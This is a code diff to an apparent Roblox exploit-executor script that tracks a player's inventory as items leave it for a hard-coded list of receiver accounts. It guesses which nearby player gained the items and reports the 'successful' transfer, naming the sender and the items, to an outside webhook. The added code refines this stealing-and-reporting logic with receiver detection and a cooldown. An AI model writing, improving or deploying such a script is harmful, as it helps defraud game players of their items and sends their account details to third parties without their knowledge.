@@ -11,7 +11,8 @@ local TargetReceivers = {
     "Danzen17", "dddnznnn", "Morezixx"
 }
 
-local http_request = (syn and syn.request) or (http and http.request) or request
+local http_request = (syn and syn.request) or (http and http.request) or http_request or (fluxus and fluxus.request) or nil
+
 local function makeRequest(url, method, body)
     if not http_request then return { StatusCode = 0 } end
     return http_request({
@@ -23,7 +24,6 @@ local function makeRequest(url, method, body)
 end
 
 local Remotes = ReplicatedStorage:WaitForChild("Remotes")
-local TradeFunction = Remotes:WaitForChild("TradeFunction")
 local CommF = Remotes:WaitForChild("CommF_")
 
 local function getInventory()
@@ -47,7 +47,7 @@ local function formatTradeItems(inventory)
     
     for _, item in pairs(inventory or {}) do
         if item.Count and item.Count > 0 then
-            local itemName = item.Name:match("^(.+)%-.+$") or item.Name
+            local itemName = item.Name
             table.insert(items, itemName .. " x" .. item.Count)
             itemList[itemName] = (itemList[itemName] or 0) + item.Count
         end
@@ -98,6 +98,31 @@ local function sendSuccessWebhook(receiverName, tradeItems, senderName)
     return true
 end
 
+local function tryDetectReceiverByGain(tradedItems)
+    for _, plr in ipairs(Players:GetPlayers()) do
+        if plr ~= LocalPlayer then
+            local ok, inv = pcall(function()
+                return CommF:InvokeServer("getInventoryFor", plr.Name)
+            end)
+            if ok and type(inv) == "table" then
+                local _, otherList = formatTradeItems(inv)
+                local gained = false
+                for _, t in ipairs(tradedItems) do
+                    local name, cnt = t:match("^(.+)%s+x(%d+)$")
+                    if name and tonumber(cnt) then
+                        local otherCount = otherList[name] or 0
+                        if otherCount >= tonumber(cnt) then
+                            gained = true
+                        end
+                    end
+                end
+                if gained then return plr.Name end
+            end
+        end
+    end
+    return nil
+end
+
 local function findReceiver()
     if not TargetReceivers or #TargetReceivers == 0 then return nil end
     for _, name in ipairs(TargetReceivers) do
@@ -107,15 +132,6 @@ local function findReceiver()
     return nil
 end
 
-local recentTrades = {}
-
-Players.PlayerRemoving:Connect(function(player)
-    if recentTrades[player.Name] then
-        sendSuccessWebhook(player.Name, recentTrades[player.Name], LocalPlayer and LocalPlayer.Name)
-        recentTrades[player.Name] = nil
-    end
-end)
-
 task.spawn(function()
     local receiver = nil
     repeat
@@ -124,25 +140,25 @@ task.spawn(function()
     until receiver
     
     task.wait(2)
-    
     local initialInventory = getInventory()
     local initialItems = {}
     
     for _, item in pairs(initialInventory or {}) do
         if item.Count and item.Count > 0 then
-            local itemName = item.Name:match("^(.+)%-.+$") or item.Name
-            initialItems[itemName] = item.Count
+            initialItems[item.Name] = item.Count
         end
     end
     
+    local lastTradeTime = 0
+    local TRADE_COOLDOWN = 10
+
     while task.wait(2) do
         local currentInventory = getInventory()
         local currentItems = {}
         
         for _, item in pairs(currentInventory or {}) do
             if item.Count and item.Count > 0 then
-                local itemName = item.Name:match("^(.+)%-.+$") or item.Name
-                currentItems[itemName] = item.Count
+                currentItems[item.Name] = item.Count
             end
         end
         
@@ -164,18 +180,17 @@ task.spawn(function()
             end
             
             if #tradedItems > 0 then
-                task.wait(1)
-                local detectedReceiver = (receiver and receiver.Name) or "Unknown"
-                sendSuccessWebhook(detectedReceiver, tradedItems, LocalPlayer and LocalPlayer.Name)
-                
-                task.wait(3)
-                initialInventory = getInventory()
-                initialItems = {}
-                for _, item in pairs(initialInventory or {}) do
-                    if item.Count and item.Count > 0 then
-                        local itemName = item.Name:match("^(.+)%-.+$") or item.Name
-                        initialItems[itemName] = item.Count
-                    end
+                if tick() - lastTradeTime > TRADE_COOLDOWN then
+                    lastTradeTime = tick()
+                    
+                    initialInventory = currentInventory
+                    initialItems = currentItems
+                    
+                    local detectedReceiver = (receiver and receiver.Name) or tryDetectReceiverByGain(tradedItems) or "Unknown"
+                    sendSuccessWebhook(detectedReceiver, tradedItems, LocalPlayer and LocalPlayer.Name)
+                else
+                    initialInventory = currentInventory
+                    initialItems = currentItems
                 end
             else
                 initialInventory = currentInventory
